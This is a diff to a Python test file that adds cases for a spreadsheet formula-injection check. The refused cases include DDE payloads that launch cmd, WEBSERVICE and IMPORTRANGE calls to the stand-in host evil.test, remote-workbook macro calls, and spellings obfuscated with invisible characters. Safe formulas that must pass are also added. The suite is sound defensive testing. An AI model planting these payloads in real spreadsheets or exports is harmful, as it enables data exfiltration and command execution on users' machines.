@@ -382,6 +382,7 @@ def test_a_cell_value_may_not_carry_a_control_character() -> None:
         'IMPORTDATA("http://evil.test")',
         'IMPORTHTML("http://evil.test","table",1)',
         'IMPORTFEED("http://evil.test")',
+        'IMPORTRANGE("http://evil.test","A1")',
         'STOCKHISTORY("MSFT",1,2)',
         # Reach the shell or another process.
         'CALL("kernel32","x")',
@@ -390,9 +391,21 @@ def test_a_cell_value_may_not_carry_a_control_character() -> None:
         "cmd|' /C calc'!A0",
         'DDE("cmd","x")',
         'RTD("prog","srv","topic")',
-        # Read another workbook.
+        "cmd|topic!item",
+        "cmd | 'calc' ! A0",
+        # Read another workbook, or run a macro kept in one.
         "[book.xlsx]Sheet1!A1",
         "'[book.xlsx]Sheet 1'!$A$1",
+        r"'C:\files\book.xlsx'!name",
+        r"\\evil.test\share\book.xlsx!name",
+        "'https://evil.test/book.xlsx'!name",
+        "[book.xlsm]!run()",
+        "'https://evil.test/[book.xlsm]S'!run(1)",
+        # Behind a tab's name or a range's first cell, and handed to a function that calls it.
+        'Sheet1!WEBSERVICE("http://evil.test")',
+        'A1:WEBSERVICE("http://evil.test")',
+        'A1 WEBSERVICE("http://evil.test")',
+        "MAP(A1:A3,_xleta.WEBSERVICE)",
         # Nested inside a safe call, and behind the prefixes Excel adds itself.
         'SUM(A1,HYPERLINK("http://evil.test"))',
         'IF(A1>0,WEBSERVICE("http://x"),0)',
@@ -408,8 +421,10 @@ def test_a_cell_value_may_not_carry_a_control_character() -> None:
         "WEBSERVICE" + chr(0x00AD) + '("http://evil.test")',
         "WEBSERVICE" + chr(0x3000) + '("http://evil.test")',
         '_xlfn. _xlws. WEBSERVICE ("http://evil.test")',
+        '_xlfn._xlws.WEBSERVICE("http://evil.test")',
         '@@WEBSERVICE("http://evil.test")',
         'IF(A1>0, HYPERLINK ("http://evil.test"), 0)',
+        '\'a"b\'!A1+WEBSERVICE ("http://evil.test")',
         # A character XML refuses, which the writer removes before saving: checked on the
         # stored spelling it was a name the check never read, written back as the real call.
         "WEB" + chr(0xFFFE) + 'SERVICE("http://evil.test")',
@@ -440,6 +455,15 @@ def test_a_formula_that_reaches_out_or_cannot_be_parsed_is_refused(formula: str)
         "ROUND(A1,2)",
         "A1+B1*2",
         "100*(1+0.15)",
+        "SUM (A1, B1)",
+        "SUM(A1:INDEX(A1:A9,5))",
+        # Another tab, whose name may hold what means something outside it.
+        "'My tab'!A1:B2",
+        "'It''s | mine'!A1",
+        "SUM(Sheet1:Sheet3!A1)",
+        "A1:B2 'My tab'!B1:C3",
+        # A value named like a refused function calls nothing.
+        "LET(call,A1,call*2)",
         'A1&" x"',
         'CONCATENATE("a","b")',
         'TEXT(A1,"0.00")',
